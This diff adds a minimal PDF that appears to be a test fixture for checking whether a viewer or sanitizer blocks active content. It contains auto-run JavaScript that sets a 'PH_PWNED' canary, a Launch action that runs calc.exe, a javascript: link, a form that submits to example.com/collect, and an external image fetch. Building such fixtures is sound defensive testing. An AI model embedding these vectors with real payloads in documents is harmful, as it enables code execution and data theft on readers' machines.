@@ -1,0 +1,51 @@
+%PDF-1.7
+1 0 obj
+<< /Type /Catalog /Pages 2 0 R /OpenAction 5 0 R /Names << /JavaScript << /Names [(a) 5 0 R] >> >> /AA << /WC 5 0 R >> >>
+endobj
+2 0 obj
+<< /Type /Pages /Kids [3 0 R] /Count 1 >>
+endobj
+3 0 obj
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 595 842] /Contents 4 0 R /Resources << /Font << /F1 << /Type /Font /Subtype /Type1 /BaseFont /Helvetica >> >> /XObject << /X1 9 0 R >> >> /AA << /O 5 0 R >> /Annots [6 0 R 7 0 R 8 0 R] >>
+endobj
+4 0 obj
+<< /Length 61 >>
+stream
+BT /F1 24 Tf 60 700 Td (This file tries to run things.) Tj ET
+endstream
+endobj
+5 0 obj
+<< /S /JavaScript /JS (globalThis.PH_PWNED = 1; if (typeof window !== 'undefined') window.PH_PWNED = 1; app.alert\('PH_PWNED'\);) >>
+endobj
+6 0 obj
+<< /Type /Annot /Subtype /Link /Rect [60 600 300 640] /A << /S /Launch /F (calc.exe) /Win << /F (calc.exe) >> >> >>
+endobj
+7 0 obj
+<< /Type /Annot /Subtype /Link /Rect [60 540 300 580] /A << /S /URI /URI (javascript:window.PH_PWNED=1) >> >>
+endobj
+8 0 obj
+<< /Type /Annot /Subtype /Widget /FT /Tx /T (a) /Rect [60 480 300 520] /AA << /F 5 0 R /K 5 0 R >> /A << /S /SubmitForm /F (https://example.com/collect) >> >>
+endobj
+9 0 obj
+<< /Type /XObject /Subtype /Image /Width 1 /Height 1 /BitsPerComponent 8 /ColorSpace /DeviceGray /F << /FS /URL /F (https://example.com/image) >> /Length 0 >>
+stream
+
+endstream
+endobj
+xref
+0 10
+0000000000 65535 f 
+0000000009 00000 n 
+0000000146 00000 n 
+0000000203 00000 n 
+0000000450 00000 n 
+0000000561 00000 n 
+0000000709 00000 n 
+0000000840 00000 n 
+0000000965 00000 n 
+0000001139 00000 n 
+trailer
+<< /Size 10 /Root 1 0 R >>
+startxref
+1331
+%%EOF
